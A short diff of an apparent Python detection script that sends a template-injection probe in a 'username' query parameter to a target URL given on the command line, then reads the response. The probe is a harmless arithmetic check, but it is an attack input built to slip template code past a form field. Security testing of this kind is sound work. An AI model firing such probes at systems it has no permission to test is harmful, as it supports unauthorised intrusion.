@@ -9,7 +9,8 @@ import urllib.parse
 import urllib.request
 
 base = sys.argv[1].rstrip("/")
-url = f"{base}/?" + urllib.parse.urlencode({"username": "{% if 1337 == 7 * 191 %}VARIANT-OK{% endif %}"})
+payload = "{% if 1337 == 7 * 191 %}VARIANT-OK{% endif %}"
+url = f"{base}/?" + urllib.parse.urlencode({"username": payload})
 try:
     body = urllib.request.urlopen(url, timeout=10).read().decode("utf-8", "replace")
 except Exception:
